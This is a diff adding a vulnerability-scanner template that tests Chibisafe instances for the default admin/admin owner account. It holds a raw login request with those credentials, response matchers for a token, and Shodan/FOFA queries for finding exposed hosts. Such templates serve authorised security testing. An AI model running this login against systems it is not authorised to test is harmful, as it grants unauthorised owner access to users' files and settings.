@@ -1,0 +1,46 @@
+id: chibisafe-default-login
+
+info:
+  name: Chibisafe - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    Chibisafe through 6.7.0 creates the owner account admin with the password admin on first start when ADMIN_PASSWORD is not set, and the password stays valid until it is changed. An attacker who logs in with these credentials gets owner and admin roles over every uploaded file, album, user and instance setting.
+  reference:
+    - https://github.com/chibisafe/chibisafe/blob/v6.7.0/packages/backend/src/utils/Util.ts
+    - https://github.com/chibisafe/chibisafe
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: chibisafe
+    product: chibisafe
+    shodan-query: http.title:"Chibisafe"
+    fofa-query: title="Chibisafe"
+  tags: chibisafe,default-login
+
+variables:
+  username: "admin"
+  password: "admin"
+
+http:
+  - raw:
+      - |
+        POST /api/auth/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"username":"{{username}}","password":"{{password}}"}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains(body, "Successfully logged in.")'
+          - 'regex("\"token\"\\s*:\\s*\"eyJ[A-Za-z0-9_-]+\\.[A-Za-z0-9_-]+\\.[A-Za-z0-9_-]+\"", body)'
+          - 'contains(body, "\"roles\"")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
